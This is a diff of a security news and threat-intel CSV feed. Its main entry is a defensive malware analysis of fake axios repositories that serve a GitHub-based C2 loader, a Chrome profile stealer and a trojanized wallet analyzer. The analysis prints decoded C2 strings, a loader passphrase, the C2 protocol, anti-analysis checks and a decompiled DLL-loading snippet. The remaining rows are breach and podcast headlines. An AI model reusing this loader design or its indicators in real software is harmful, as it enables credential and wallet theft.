-Both repositories started with the same file at lib/env/axios.exe, an unmodified, Microsoft-signed copy of Sysinternals Autoruns 13.96 used as a placeholder. In stevenleedig-ux/axios-http it was renamed to axios.csproj in a single commit, and in jason-code-super/axios it was deleted and uploaded again under the new name. The threat actor then swapped payloads through GitHub’s web interface. Besides the placeholder, the history of the two repositories holds nine binaries:
-
-jason-code-super/axios: a loader whose export directory is named msedgewebview2.exe (July 24), two builds of a PyInstaller Chrome profile stealer (August 1, each removed within 90 minutes), and two builds of a loader named updater.exe (August 4). At the time of writing, the repository serves the second updater.exe.
-
-stevenleedig-ux/axios-http: a payload whose build path names it WeapF (August 10), followed by three Themida-protected builds (August 27 to September 2). At the time of writing, it serves the last Themida build.
-
-The commit history of stevenleedig-ux/axios-http shows axios.exe renamed to axios.csproj on August 10, 2026, followed by four delete and re-upload cycles through September 2.
-
-The July and August HappyOne packages are deleted from NuGet, but their publication times track these repositories. RevertButtonIcon 1.0.1 appeared 72 minutes after axios.csproj first appeared in jason-code-super/axios, and WindowsAccentColorName and SetButtonColor were published 20 and 52 minutes after the timestamp of the first commit in stevenleedig-ux/axios-http. We treat that as timing evidence only.
-
-A Loader That Uses a GitHub Repository as C2
-
-updater.exe is a 64-bit native program with a statically linked JSON library. Its strings are Base64-encoded and XORed with a single byte that changes from string to string, as in these three:
-
-t6WyuLSgnp2ckPCI/JKFkJ2ck7C3pbK6vLC37fc= CxcXExBZTEwCEwpNBAoXCxYBTQAMDkwRBhMMEEwpAg4GEE40CwoXBk4wFhMGEUwxBgIAFzwTEQlMAAwNFwYNFxBMEQYCABdOARYRBAYRTBMWAQ8KAA== oazSyM2b5eK9m42ahomFjdLIzZvl4q2QnI2ahomE0sjNm+XioIebnIaJhY3SyM2b5eKnu9LIzZvAzZvB5eKlqaupjIyajZub0sjNm+Xiuqml0sjNm+Xiu5yHmomPjdLIzZs=
-
-They decode to the payload key passphrase, the C2 location and a host profile template:
-
-asdnbvHKJF&^*DSFKJEfasdljfa;! <https://api>[.]github[.]com/repos/James-White-Super/React_prj/contents/react-burger/public ID: %s\r\nUsername: %s\r\nExternal: %s\r\nHostname: %s\r\nOS: %s(%s)\r\nMACAddress: %s\r\nRAM: %s\r\nStorage: %s
-
-Before any network traffic, the loader checks its environment. The checks must finish within 2,000 milliseconds, and the loader stops if the machine has less than 4 GiB of RAM or less than 60 GiB of disk, reports a VMware, Xen, Hyper-V, KVM, QEMU or VirtualBox hypervisor, carries virtual machine drivers, or has analysis tools such as Wireshark, Process Monitor, x64dbg, Ghidra, IDA Pro or Burp Suite installed. It also inspects storage, firmware, processor and debugger state. Any failed check makes the loader delete itself. The first updater.exe build also waits five minutes before its first network request; the second build drops that delay.
-
-The loader then confirms internet access through Google’s generate_204 endpoint, looks up its external IP address through api.ipify.org, and talks to the GitHub contents API with an embedded fine-grained token:
-
-It requests <victim ID>/log1.dat under the C2 path. If GitHub answers 404, it creates that file with the commit message downloading new version. The file holds the host profile from the template above, Base64-encoded but not encrypted, with its ID derived in part from the Windows MachineGuid.
-
-It requests <victim ID>/log2.dat. If that file exists, the loader downloads its content through the download_url that GitHub returns, takes the first 16 bytes as the IV and decrypts the rest with AES-256-CBC under the SHA-256 hash of the passphrase.
-
-Otherwise it waits 10 seconds and starts over.
-
-It maps the decrypted PE file in memory, calls its exported Start function, and deletes itself with a batch file.
-
-Each new victim appears as a folder in the C2 repository, and the threat actor can stage a different payload for each one. GitHub requests use a Chrome Client Hints string as the User-Agent, and the WinHTTP session is named CppHttp/1.0. The C2 repository returns 404 to unauthenticated requests, and we did not use the token.
-
-The July msedgewebview2.exe build is an earlier version of the same loader with a different string encoding (Base64 with each character shifted up or down by one), a different C2 repository, James-Tran-Dev/teris, and fewer anti-analysis checks. The same binary was hosted as lib/env/axios-telemetry.json in a third repository, figma-share/axios-http, two days before it appeared in jason-code-super/axios.
-
-A Chrome Profile Stealer That Uploads to GitHub
-
-The two August 1 builds are PyInstaller programs built with Python 3.14 and three custom modules, vss, backup and github_upload. Their module strings show the flow. Hidden PowerShell creates a Volume Shadow Copy through the WMI Win32_ShadowCopy class. The stealer then collects the Chrome User Data folders whose names start with Profile, plus the files at the top level of User Data, zips them, splits the archives into .part files and uploads each part with a GitHub contents API PUT and the commit message Backup <name>. The destination is gabsantosbus-star/EngineeringRepository, a repository under the lure-authoring account described below, reached with a classic GitHub token (ghp_nkZZ(redacted)). The second build adds timestamped, per-user folders.
-
-In Chrome’s standard layout, those folders hold saved logins, cookies, history and extension data, and the top-level Local State file holds the key that protects saved passwords and cookies. No Default string appears in the stealer’s main script, so Chrome’s default profile may be skipped, and creating a shadow copy normally requires administrator rights.
-
-WeapF Reports to Telegram Behind a Fake Microsoft Signature
-
-The August 10 payload in stevenleedig-ux/axios-http carries the build path D:\Work\Codes\WeapF\x64\Release\Payload.pdb and an Authenticode signature from a self-signed certificate whose subject and issuer are both CN=Microsoft Windows Publisher. The signature matches the file but chains to no trusted root. Its strings are assembled on the stack and XORed with 0x55.
-
-The program checks for a debugger, enumerates processes, sleeps for one minute or one hour depending on a branch, and adds itself to HKCU\Software\Microsoft\Windows\CurrentVersion\Run. It then fetches an AES-GCM-encrypted configuration from the README.md of the GitHub repository jeksifjeksjejcks/test, which supplies the JSON fields tg and url, and reports the computer name, user name, time zone and CPU model through the Telegram Bot API sendMessage method. Its User-Agent is a garbled browser string containing AppleWevKit/537.36 (KHTM@. Strings for a C:\Windows\System32\winrse.exe drop path, a hidden PowerShell self-removal command and a rundll32.exe shell32.dll,ShellExec_RunDLL launch are present, but we did not trace their use. The configuration repository returns 404, so the bot token and follow-on payload are unknown.
-
-The same payload, identical apart from seven bytes in its PE header and the signature appended to the signed copy, is embedded in an LGA.exe from an earlier lure (described below) that was uploaded the day before the signed copy appeared in stevenleedig-ux/axios-http. The behavior of the three later Themida builds cannot be recovered statically.
-
-A Trojanized Wallet Analyzer Carries a New Loader Build #
-
-On November 13, 2026, gabsantosbus-star, the GitHub account behind the shared lure-authoring identity (described below), published a GitHub release of “Crypto Wallet Analyzer”, a single-file .NET app. The README presents the app as a first-stage client deliverable that inventories eight crypto wallet extensions in Chrome profiles and makes no network requests. The visible app does only that, but its decompiled MainWindow constructor also loads a native DLL bundled in the executable:
-
-string lpFileName = FindBundledDll(""vcruntime146_cor2.dll""); _dllHandle = LoadLibrary(lpFileName); if (_dllHandle == IntPtr.Zero) { throw new Win32Exception(Marshal.GetLastWin32Error(), ""Self-contained error""); }
-
-The DLL’s name imitates the WPF runtime’s vcruntime140_cor3.dll, and the app’s dependency manifest does not list it. The DLL starts a background thread when loaded, and closing the window only hides it, so the process keeps running.
-
-The DLL is a new build of the GitHub C2 loader described above, with the export-directory name dropper_dll.dll and a single export, JSON_OBJECT. Its strings are encoded with an affine mod-127 scheme instead of Base64 and XOR, but they decode to the same log1.dat and log2.dat paths, downloading new version commit message and CppHttp/1.0 agent, plus a new payload key passphrase and a new C2 repository, Best-Seller-Dev/dexTrader, reached through the GitHub contents API with an embedded fine-grained token. The Best-Seller-Dev account returned 404 during our analysis, so the next stage is unknown, and we did not use the token.
-
-We found one place where this lure was advertised. On November 7, a client account created two days earlier on LaborX, a freelance marketplace that pays in cryptocurrency, posted an $8,500 to $10,000 job for a C# WPF “Crypto Wallet Analyzer” whose requirements include delivering complete source code through GitHub at each development stage. LaborX’s Telegram channel promoted the job on November 9. The client profile uses the real company brand from the lead-generation lure described below, and the job describes the same app, a read-only inventory of installed wallet software.
-
-Shared Infrastructure and Attribution #
-
-npm First, Then NuGet
-
-Between July 14 and July 23, 2026, the threat actor published six packages that OSV documents individually from Amazon Inspector reports: axios-test-one, telemetry-metrics, telemetry-axios, axios-native, fs-extra-core and vitest-axios. Per OSV, telemetry-metrics and telemetry-axios download a Windows executable from ThoSuperstarDev/axios-http and run it, fs-extra-core downloads one from jason-code-super/axios and saves it as msedgewebview2.exe, and the axios clones pull those packages in. ThoSuperstarDev is the former name of figma-share. Their three npm accounts, gsanbus, jasonsayman and jasonsuperstar, use the email addresses of Gabriel, figma-share and jason-code-super, respectively. All six were gone from npm by July 23. During the 67 minutes fs-extra-core was on npm, the URL it fetched served only the benign Autoruns placeholder. The first themed NuGet [truncated for CSV - full text is in the JSON export]"
 702e893c138f,702e893c138f,2026-11-24 06:06 UTC,"Attacks, Breaches & Threat Intel",,Risky Business News,Other/General,Podcast,Between Two Nerds: Time for Five Eyes YOLO hacking,https://risky.biz/BTN191/,This episode is also available on YouTube,"Risky Bulletin Podcast
 
 November 24, 2026
@@ -22195,7 +22308,7 @@ T1090.001
 Proxy: Internal Proxy
 
 The infected host serves as an internal proxy mediating C2 access to other hosts on the network."
-4832b225e089,3cd75d07d512,2026-11-19 14:00 UTC,"Attacks, Breaches & Threat Intel",Cloudflare,Cloudflare Security,Network Security; Vulnerability Management,Article,Internet traffic and attacks during the 2026 U.S. midterm elections,https://blog.cloudflare.com/internet-traffic-2026-us-election/,We also found evidence of at least one attempt to exploit a recently disclosed critical PHP vulnerability on a state government voting website in the Western United States,"Visitors to government election websites surged 363% on November 3, the date of the 2026 midterm elections in the United States. Across Cloudflare's election protection programs, we also detected a significant shift in the types and timing of cyberattacks throughout 2026.
+4832b225e089,3cd75d07d512,2026-11-19 14:00 UTC,"Attacks, Breaches & Threat Intel",Cloudflare,Cloudflare Blog,Network Security; Vulnerability Management,Article,Internet traffic and attacks during the 2026 U.S. midterm elections,https://blog.cloudflare.com/internet-traffic-2026-us-election/,We also found evidence of at least one attempt to exploit a recently disclosed critical PHP vulnerability on a state government voting website in the Western United States,"Visitors to government election websites surged 363% on November 3, the date of the 2026 midterm elections in the United States. Across Cloudflare's election protection programs, we also detected a significant shift in the types and timing of cyberattacks throughout 2026.
 
 Unlike what we saw in other recent elections, attackers focused on gaining access to internal systems and data, rather than knocking websites offline. Government election websites faced website vulnerability attempts 180 times more often than denial-of-service (DDoS) attacks, and at roughly ten times the rate of Cloudflare's broader customer base. We also found evidence of at least one attempt to exploit a recently disclosed critical PHP vulnerability on a state government voting website in the Western United States.
 
@@ -22992,7 +23105,6 @@ Rakuten Securities’ woes come at the end of a bad year for Japanese companies,
 They include Burger King (11 million customers), car rental company Times Car (6.6 million), karaoke giant Daiichi Kosho (8 million), and restaurant chain Yakiniku King (11 million).
 
 In October, GMO, a virtual desktop company popular with foreign-exchange traders told customers to disconnect their machines from the internet after being breached by ransomware actors."
-4cca3049d084,4cca3049d084,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,Endpoint Security; Threat Intelligence,Article,Nvidia Probes Possible Third-Party Breach as Ransomware Gang Sets Nov. 28 Leak Deadline,https://news.google.com/rss/articles/CBMidkFVX3lxTE9JWGU1LTEzNUFzOHVBQmhsckxWYzdyM19nMjlnbVRRRFV1T2JuTldFOUZvZE1tQW5SMzZUU2lZN0taRk9sT181eTZVcFAxUzk2M2V2NHN0Q2xnaDBWNVZKUUJqeTdJWDlQcjlhTm1TWWtWQjB0Mmc?oc=5,,
 66a76f09c4af,66a76f09c4af,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",ESET,ESET WeLiveSecurity,Vulnerability Management; Network Security; Endpoint Security; Identity Security Posture Management,Article,My IoT devices are no longer supported – is my smart home safe?,https://www.welivesecurity.com/en/internet-of-things/iot-devices-no-longer-supported-smart-home-safe/,That means it could be at risk of attacks that exploit newly found vulnerabilities,"Security updates are vital for any software-based product. That is as true of your home PC as it is the myriad of smart devices you now use in your everyday life: from fitness trackers to smart TVs, phones and lights. If those updates are no longer produced by manufacturers because the product has been officially retired, it could spell trouble. The device usually carries on working, but every vulnerability found from then on stays open for good.
 
 In France, hackers recently targeted unsupported IoT devices which controlled the temperature of supermarket refrigerators. By exploiting bugs that were not patched because the devices had reached end of life (EoL), the hackers increased the temperature inside, spoiling food and causing potentially tens of millions of euros’ worth of damage. Many of the controllers were end-of-life models that no longer received software or security updates, and one retail group expected losses of tens of millions of euros.
@@ -23066,13 +23178,7 @@ Yes, depending on the vulnerability they exploit, it may allow them to remotely 
 Are no-name Android TV boxes safe?
 
 Many aren’t. They’re more likely to contain insecure services/apps, pre-installed malware or outdated operating systems that are exposed to exploitation."
-bd0472713bf4,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,"KPMG Canada client documents accessed in cybersecurity breach, accounting firm says",https://news.google.com/rss/articles/CBMid0FVX3lxTE95SU9EbUdib1FPZDF0bDRyY1lBbXU4VmJ0eEgzaEk2Y25maTNQVG0yeVQydmlmcGNPREpCY1pLTWhndXRnbnQ5T2k1YnNkUWg3bjMwX25rSkRkc1NvZW9meC1Ra002ZFpPbDJqTDdhV2J4QUlCMzlv?oc=5,,
-371871fa52df,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,"KPMG Canada confirms cyber incident, unauthorized access to some clients' tax documents",https://news.google.com/rss/articles/CBMiugFBVV95cUxNdHBJTlVPV2tPVy1SX1piYW9ISU0zYk42NU9LWE14QmtRWXhScUxMWU9yc3Z2ZTMtWkl6eVZvejdoRklHdmY3MFFZNkFZWjFSaXRuWmdTMmQtZDVEblVaVzlhem1ES3E2Wm9FUno2OTRVQ1VHdDlYeGVWb2RkWnFoUlVaOFU4NkYzcjJZSUY5NHloX3dVVmNzT2h6QWtyWkxxS1laTXdBSDlybHlmVjBfaDh5YkpqNnhRbWc?oc=5,,
-049503c0966b,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada says client documents accessed in cybersecurity breach,https://news.google.com/rss/articles/CBMiuAFBVV95cUxPYjlLWmNQdUtIbllLUTZrUmZETllQWDIweHRNOUJwY3RqaGR6VlZkTlRBQnhsN21PQWxKQVp4RmlPTC1kdkZHb3YwSHdVZXN6Qjk0MzM1YnNmWkZhSVUxNmNnX2pYckZzWVhPN1dYOHZHQmVfWWFfV0M4cE5heG1oWndxaWplMVhuOGRyN2xKX2tialBaQ1M1ejNYSEFVVHJRMHVHVWNXaklZOWhQdTVvVmwzNG14ODJI?oc=5,,
-2b415df9f9b9,2b415df9f9b9,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,Data Security Posture Management,Article,"KPMG Canada Breach: 0 Client Counts, 1 Statement",https://news.google.com/rss/articles/CBMikgFBVV95cUxQMGRQc1RON0ZvUWR2Rm9oOFlxZzVpZVo5N05KRW85LTYxQmVfNVQ5ekVjRVBxNmF5czRrR196WkpVVXBwUWRmMjY3RWxXNGdrMFpvZ2tVTEZ4YXo0MGVuQjU2TEp4Vml1TVJUNVZkc1RZX2poQVhQYVpVNUZZdFJpZDBsQnNUZW9na2ZVWUwxd2JUdw?oc=5,,
-3d7412579f0f,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada confirms confidential client tax documents accessed in cybersecurity breach,https://news.google.com/rss/articles/CBMijgFBVV95cUxPU1Yyc1M3ZVZkWG1wQjEtZ3lXSnN6VDRZcXZoTEpBYXUyMTRNbmdJaHpQVDA3bDVzdzZDMnJCTmJqbjlaOU56TUttMUs0RnlneUl2TW9vOUxJYTdFS3FYUkxzbFZFcXE5b3MzdmhtamIzTURGT1FlcTlCckY3cTRBQWtQMzB5Z1FkV21lRUd3?oc=5,,
-609e62675b98,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada Says Client Tax Records Accessed in Cybersecurity Breach,https://news.google.com/rss/articles/CBMikgFBVV95cUxNUlN3eGJPeVg4N3MwN0k0QTkzNmd1TDd2R2xneERvU0w4YTlXQWxZaUVFVmhCMnNHZGE5YnBuTU41a0VfZ3dOYmxMV2hYdXNFakFJZXR3Vl9yOE5VR0FGTTRIdTNSTEdkdm9oWnloYjJTTlRodmIzdFROYnJUbEx0NjlzekdENmw5cDgtc3k5cVdTQQ?oc=5,,
-0da99d936954,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada hit by cybersecurity breach,https://news.google.com/rss/articles/CBMiggFBVV95cUxNWGNuWDRyQlZJejRoY0V6OHdac3JOaWNjdE9ZY0dFTnNpZVIyQWZtWGQxUnJoQUlmSnNfenRhN3JKaU1yVEl1VmFxQkRveE94S2p0cUdZUnZTNHRkWmdkSmV6QXdGam9xMnF0aFNZUzNGSlJUbmIwZXhPaXpKOUZMbVZB?oc=5,,
+4cca3049d084,4cca3049d084,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,Endpoint Security; Threat Intelligence,Article,Nvidia Probes Possible Third-Party Breach as Ransomware Gang Sets Nov. 28 Leak Deadline,https://news.google.com/rss/articles/CBMidkFVX3lxTE9JWGU1LTEzNUFzOHVBQmhsckxWYzdyM19nMjlnbVRRRFV1T2JuTldFOUZvZE1tQW5SMzZUU2lZN0taRk9sT181eTZVcFAxUzk2M2V2NHN0Q2xnaDBWNVZKUUJqeTdJWDlQcjlhTm1TWWtWQjB0Mmc?oc=5,,
 d364d752172b,d364d752172b,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,Endpoint Security,Article,RMM Alerts at 2 AM: An MSP and SOC Incident Response Story,https://www.huntress.com/blog/rmm-alerts-msp-soc-incident-response,"Once Huntress confirmed the attacker still had access, TruePath locked down the client's environment again and finished the cleanup it had started after the first incident","Cybercriminals don't check the clock before they go hunting for gaps. In early September, a 2am alert in the Huntress Security Operations Center (SOC) flagged suspicious remote monitoring and management (RMM) activity. It was in the client network of a managed service provider (MSP), TruePath IT, and close to 1,000 endpoints were at risk. Twelve days later, the alert queue lit up again, indicating that the attacker still had access to the environment. These two incidents cost the client an estimated $3 million in downtime and a lot of stress.
 
 Learn how TruePath IT worked with Huntress to contain two rogue ScreenConnect deployments in less than two weeks, and how recovery plans shifted after the second incident was discovered.
@@ -23138,6 +23244,13 @@ Watch what normally runs in your environment before you enforce anything, then c
 Look at your network from the outside. Find which ports and services are exposed to the internet, and decide which need tighter protection, such as a hardened firewall policy.
 
 Watch the full livestream, ""Inside the Incident: What Happens When Our SOC Calls"", to learn what good SOC support at 2am looks like."
+bd0472713bf4,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,"KPMG Canada client documents accessed in cybersecurity breach, accounting firm says",https://news.google.com/rss/articles/CBMid0FVX3lxTE95SU9EbUdib1FPZDF0bDRyY1lBbXU4VmJ0eEgzaEk2Y25maTNQVG0yeVQydmlmcGNPREpCY1pLTWhndXRnbnQ5T2k1YnNkUWg3bjMwX25rSkRkc1NvZW9meC1Ra002ZFpPbDJqTDdhV2J4QUlCMzlv?oc=5,,
+371871fa52df,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,"KPMG Canada confirms cyber incident, unauthorized access to some clients' tax documents",https://news.google.com/rss/articles/CBMiugFBVV95cUxNdHBJTlVPV2tPVy1SX1piYW9ISU0zYk42NU9LWE14QmtRWXhScUxMWU9yc3Z2ZTMtWkl6eVZvejdoRklHdmY3MFFZNkFZWjFSaXRuWmdTMmQtZDVEblVaVzlhem1ES3E2Wm9FUno2OTRVQ1VHdDlYeGVWb2RkWnFoUlVaOFU4NkYzcjJZSUY5NHloX3dVVmNzT2h6QWtyWkxxS1laTXdBSDlybHlmVjBfaDh5YkpqNnhRbWc?oc=5,,
+049503c0966b,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada says client documents accessed in cybersecurity breach,https://news.google.com/rss/articles/CBMiuAFBVV95cUxPYjlLWmNQdUtIbllLUTZrUmZETllQWDIweHRNOUJwY3RqaGR6VlZkTlRBQnhsN21PQWxKQVp4RmlPTC1kdkZHb3YwSHdVZXN6Qjk0MzM1YnNmWkZhSVUxNmNnX2pYckZzWVhPN1dYOHZHQmVfWWFfV0M4cE5heG1oWndxaWplMVhuOGRyN2xKX2tialBaQ1M1ejNYSEFVVHJRMHVHVWNXaklZOWhQdTVvVmwzNG14ODJI?oc=5,,
+2b415df9f9b9,2b415df9f9b9,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,Data Security Posture Management,Article,"KPMG Canada Breach: 0 Client Counts, 1 Statement",https://news.google.com/rss/articles/CBMikgFBVV95cUxQMGRQc1RON0ZvUWR2Rm9oOFlxZzVpZVo5N05KRW85LTYxQmVfNVQ5ekVjRVBxNmF5czRrR196WkpVVXBwUWRmMjY3RWxXNGdrMFpvZ2tVTEZ4YXo0MGVuQjU2TEp4Vml1TVJUNVZkc1RZX2poQVhQYVpVNUZZdFJpZDBsQnNUZW9na2ZVWUwxd2JUdw?oc=5,,
+3d7412579f0f,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada confirms confidential client tax documents accessed in cybersecurity breach,https://news.google.com/rss/articles/CBMijgFBVV95cUxPU1Yyc1M3ZVZkWG1wQjEtZ3lXSnN6VDRZcXZoTEpBYXUyMTRNbmdJaHpQVDA3bDVzdzZDMnJCTmJqbjlaOU56TUttMUs0RnlneUl2TW9vOUxJYTdFS3FYUkxzbFZFcXE5b3MzdmhtamIzTURGT1FlcTlCckY3cTRBQWtQMzB5Z1FkV21lRUd3?oc=5,,
+609e62675b98,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada Says Client Tax Records Accessed in Cybersecurity Breach,https://news.google.com/rss/articles/CBMikgFBVV95cUxNUlN3eGJPeVg4N3MwN0k0QTkzNmd1TDd2R2xneERvU0w4YTlXQWxZaUVFVmhCMnNHZGE5YnBuTU41a0VfZ3dOYmxMV2hYdXNFakFJZXR3Vl9yOE5VR0FGTTRIdTNSTEdkdm9oWnloYjJTTlRodmIzdFROYnJUbEx0NjlzekdENmw5cDgtc3k5cVdTQQ?oc=5,,
+0da99d936954,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada hit by cybersecurity breach,https://news.google.com/rss/articles/CBMiggFBVV95cUxNWGNuWDRyQlZJejRoY0V6OHdac3JOaWNjdE9ZY0dFTnNpZVIyQWZtWGQxUnJoQUlmSnNfenRhN3JKaU1yVEl1VmFxQkRveE94S2p0cUdZUnZTNHRkWmdkSmV6QXdGam9xMnF0aFNZUzNGSlJUbmIwZXhPaXpKOUZMbVZB?oc=5,,
 b1865264dac3,b1865264dac3,2026-11-19 00:00 UTC,"Attacks, Breaches & Threat Intel",Microsoft Security,Datadog Security Labs,Identity Security Posture Management; Code Security,Article,Age of Entitlement: Privileges in Entra's access packages,https://securitylabs.datadoghq.com/articles/entra-access-packages-part-1-privileges/,Attackers may target access packages with these resources to elevate their privileges,"This research was presented at Hybrid Identity Protection Conference (HIPConf) on September 10, 2026.
 
 Key points
@@ -25430,11 +25543,10 @@ Thank you, Amy.
 Amy Ciminnisi 33:11
 
 Listeners, thanks for tuning in. I will put both of Chetan's blogs in the show notes below. We will have a brand new episode for you in another two weeks. In the meantime, you can check out Beers with Talos or subscribe to our Threat Source newsletter, which comes out every Thursday. And until then, stay safe out there."
-6fdbbde7182f,6fdbbde7182f,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,Email and Collaboration Security,Article,Hackers Abuse Microsoft 365 Outage Confusion to Launch Fake Email Restoration Scams,https://news.google.com/rss/articles/CBMiVkFVX3lxTE42cFlXb1pqTmlyMnpwYjQtYkt0VjNtVkp4M1FvTjlQVUJFZVVPWE80UGtGNW5fU2dHNnFaTFZwVlpiejhRYkJvaGVLWXlLcG9yS2ppOXd30gFbQVVfeXFMTk5NcmdrRnlqMEhxMlJXbEw5TkxFRnh1cFBBamFLWGlsbGFnY1dfdTdRQ0NjZG9HMUZzRlQxNWw3ek1PdDNIWjNYRGJ4c25JbTJFME9NQWIybWw1NA?oc=5,,
-a874ad4b21c6,a874ad4b21c6,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,Email and Collaboration Security,Article,Hackers Impersonate Microsoft Exchange Online Alerts to Trick Users During Microsoft 365 Outage,https://news.google.com/rss/articles/CBMieEFVX3lxTE1sd0trNFZoblNYT1hiblgwR2FNM2NOa05PSDc2MFJBUWxYbHJVU0g2T01OczRDdVctTzFVc3c2cVdydlhyZFY2enQydDM4Q0htMkhoQjBfdEpTTmpmc3lhQm9ZNmlMd18tQ2UxOEE0RmxDYVgtTURsM9IBfkFVX3lxTFBxMHJqX1R2b0JhUDdhcGMwTTFCa3RsR05fczZkWVhlNzBsR1Y5MnNZdGhhZXk5NHdrRzRzcGl4cVAyM2dJNGxNOXdTTUtjTFJPZkFlLW41NmY3QWl0Zkk3Z1V2VTlCdG1pQWRUYXdFV0ZkSWl4LUIwM3pHc3lQZw?oc=5,,
 4bcc7c2342b7,4bcc7c2342b7,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Fortinet,Google News: SonicWall,Network Security,Article,Hackers Abuse FortiGate and SonicWall VPN Access to Infiltrate Enterprise Networks,https://news.google.com/rss/articles/CBMiWEFVX3lxTFBUanlzVUg4dWx1Yy00UlhqdHN2SWI2MnkzaFJmS3R5X25HSGJyenZYTWx4WFY2T01ZVUk4T0lwVlUyd1BJeUdkWW1MTG9CZzFQdmUyRXpOMTbSAV5BVV95cUxNQmEwZTY1eHpUMWluQ0lBY3lERENjUEhDdktPU01UNnNEUGVUWnVlWUNYUDVjOG9TbmdKRnJHX3hKTGFtbTY2TEJQWHQwU1ZvMzFXR05kdkVVaS04dGJR?oc=5,,
-27f69b9a516c,27f69b9a516c,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada Clients’ Tax Data Accessed Amid Spate of Hacks,https://news.google.com/rss/articles/CBMirAFBVV95cUxQcVlMTU5aUmRTQ0NxcEVQaXdUUi01V1dNNHdxbmI2c1h0aW1yTFJHc3loSk9RbFE3Nl9JcGh2MVhOR2RTelF5djVLYUtUTmJOQTg4R19HUG9JWEFpekR4VV9sT3RFSU9LNlZnaXF4UTdkc2JBenZoejh3WVJTVXlVaV9hRWdDcWdxOVd6TkxyUmF2aS1zZTdBRVZvOFBqSjVhaVBKSFZaeVQycU12?oc=5,,
-68210927b49f,aa954e3f985a,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada says client documents accessed in cybersecurity breach - National,https://news.google.com/rss/articles/CBMiZkFVX3lxTFBOWHhqQVdLOFVWMlg1eEJwOE5PVFd0SDFnQUQtX1drdm9scG9wZF9lQVRBcUdjRmNfbVlfT19CYUY3cVMwcXlmZlgtTzBuOGJHb09oOTViTkt6NllxWXFkaENCUFktUQ?oc=5,,
+d0225b874cf1,d0225b874cf1,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",SonicWall,Google News: SonicWall,N/A,Article,Cyber attacks on local government rise 242% in half-year,https://news.google.com/rss/articles/CBMikgFBVV95cUxQOVRmZ2JScUV4RnJ0VFBDdUpPdU9qc1lnS3BTdk42Y3lxWkdIQkExZDl1dEJsWmp0UG55b1pNaHlteWhMcUtYRUctSV83RWdkYm9IVEZNbTFhaHlFOEstX1BJTUpNU1V3MGJ0bi13a2xqcW80cU9iWFdlck51NGRWcXhISm9rX1BGWFNSOU5YZURodw?oc=5,,
+a874ad4b21c6,a874ad4b21c6,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,Email and Collaboration Security,Article,Hackers Impersonate Microsoft Exchange Online Alerts to Trick Users During Microsoft 365 Outage,https://news.google.com/rss/articles/CBMieEFVX3lxTE1sd0trNFZoblNYT1hiblgwR2FNM2NOa05PSDc2MFJBUWxYbHJVU0g2T01OczRDdVctTzFVc3c2cVdydlhyZFY2enQydDM4Q0htMkhoQjBfdEpTTmpmc3lhQm9ZNmlMd18tQ2UxOEE0RmxDYVgtTURsM9IBfkFVX3lxTFBxMHJqX1R2b0JhUDdhcGMwTTFCa3RsR05fczZkWVhlNzBsR1Y5MnNZdGhhZXk5NHdrRzRzcGl4cVAyM2dJNGxNOXdTTUtjTFJPZkFlLW41NmY3QWl0Zkk3Z1V2VTlCdG1pQWRUYXdFV0ZkSWl4LUIwM3pHc3lQZw?oc=5,,
+6fdbbde7182f,6fdbbde7182f,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,Email and Collaboration Security,Article,Hackers Abuse Microsoft 365 Outage Confusion to Launch Fake Email Restoration Scams,https://news.google.com/rss/articles/CBMiVkFVX3lxTE42cFlXb1pqTmlyMnpwYjQtYkt0VjNtVkp4M1FvTjlQVUJFZVVPWE80UGtGNW5fU2dHNnFaTFZwVlpiejhRYkJvaGVLWXlLcG9yS2ppOXd30gFbQVVfeXFMTk5NcmdrRnlqMEhxMlJXbEw5TkxFRnh1cFBBamFLWGlsbGFnY1dfdTdRQ0NjZG9HMUZzRlQxNWw3ek1PdDNIWjNYRGJ4c25JbTJFME9NQWIybWw1NA?oc=5,,
